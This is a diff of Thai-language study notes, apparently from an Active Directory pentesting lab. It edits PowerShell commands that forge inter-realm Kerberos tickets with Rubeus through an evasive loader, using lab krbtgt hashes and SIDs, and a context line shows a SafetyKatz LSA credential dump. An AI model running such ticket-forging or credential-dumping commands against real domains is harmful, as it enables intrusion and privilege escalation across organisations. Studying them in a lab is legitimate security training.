@@ -97,19 +97,7 @@ SafetyKatz.exe -Command '"lsadump::lsa /patch"'
 **ขั้นที่ 2 — Forge Inter-realm TGT**
 
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/EUROCORP.LOCAL /rc4:8dcfee918b47ef114e831d49b53b7704 /domain:eurocorp.local /sid:S-1-5-21-719815819-3726368948-3917688648 /sids:S-1-5-21-335606122-960912869-3279953914-519 /ldap /user:Administrator /nowrap
-```
-
-```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/eurocorp.local /domain:eurocorp.local /rc4:8dcfee918b47ef114e831d49b53b7704 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
-```
-
-```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/DOLLARCORP.MONEYCORP.LOCAL /rc4:163373571e6c3e09673010fd60accdf0 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
-```
-
-```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/DOLLARCORP.MONEYCORP.LOCAL /aes256:964a5fd4834398c7760aa9c95cd7597e8494ce207abe16373d5be2e33338b92e /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/DOLLARCORP.MONEYCORP.LOCAL /rc4:9d8dc96c878b7168cbc1e1c505cb6bde /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
 ```
 
 ค่าสำคัญครับ
